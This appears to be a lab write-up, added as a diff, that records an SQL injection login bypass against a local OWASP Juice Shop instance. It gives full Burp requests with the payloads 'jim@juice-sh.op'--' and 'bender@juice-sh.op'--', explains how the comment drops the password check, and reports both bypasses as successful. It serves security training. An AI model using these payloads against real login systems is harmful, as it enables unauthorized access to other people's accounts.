@@ -1,0 +1,116 @@
+# SQLi-003 — Authentication Bypass (Jim & Bender)
+
+## 1. Target Endpoint
+
+```http
+POST /rest/user/login
+```
+
+**Vulnerable parameter:** `email`
+
+**Testing tool:** Burp Suite Repeater
+
+**Environment:** Local OWASP Juice Shop
+
+---
+
+## 2. Jim Authentication Bypass
+
+### Request
+
+```http
+POST /rest/user/login HTTP/1.1
+Host: 127.0.0.1:42000
+Content-Type: application/json
+
+{
+  "email": "jim@juice-sh.op'--",
+  "password": "1234"
+}
+```
+
+### Payload
+
+```text
+jim@juice-sh.op'--
+```
+
+---
+
+## 3. Bender Authentication Bypass
+
+### Request
+
+```http
+POST /rest/user/login HTTP/1.1
+Host: 127.0.0.1:42000
+Content-Type: application/json
+
+{
+  "email": "bender@juice-sh.op'--",
+  "password": "1234"
+}
+```
+
+### Payload
+
+```text
+bender@juice-sh.op'--
+```
+
+---
+
+## 4. Why do we use `'--`?
+
+Let's understand the SQL query the application might be constructing.
+
+Imagine the backend creates this query:
+
+```sql
+SELECT * FROM Users
+WHERE email = 'INPUT'
+AND password = 'PASSWORD';
+```
+
+Your input:
+
+```sql
+jim@juice-sh.op'--
+```
+
+Could make it become:
+
+```sql
+SELECT * FROM Users
+WHERE email = 'jim@juice-sh.op'--'
+AND password = '1234';
+```
+
+### What each part does
+
+| Payload | Meaning |
+|---|---|
+| `jim@juice-sh.op` | Identifies the target account |
+| `'` | Closes the SQL string containing the email |
+| `--` | Starts a SQL single-line comment |
+
+### Key concept
+
+The `--` comment can make the database ignore the remaining password condition, so the query may only check whether Jim's account exists.
+
+### Why does this work?
+
+Because the application is likely inserting user input directly into an SQL query instead of using a prepared statement.
+
+This is an example of SQL injection manipulating the *logic of the query*, not simply entering an unusual email.
+
+**Note:** The SQL shown is an illustrative reconstruction, not a query capture from the application's source code. The successful login is the actual evidence.
+
+---
+
+## 5. Test Result
+
+- Jim authentication bypass: Successful
+- Bender authentication bypass: Successful
+- Password validation: Bypassed in both tests
+
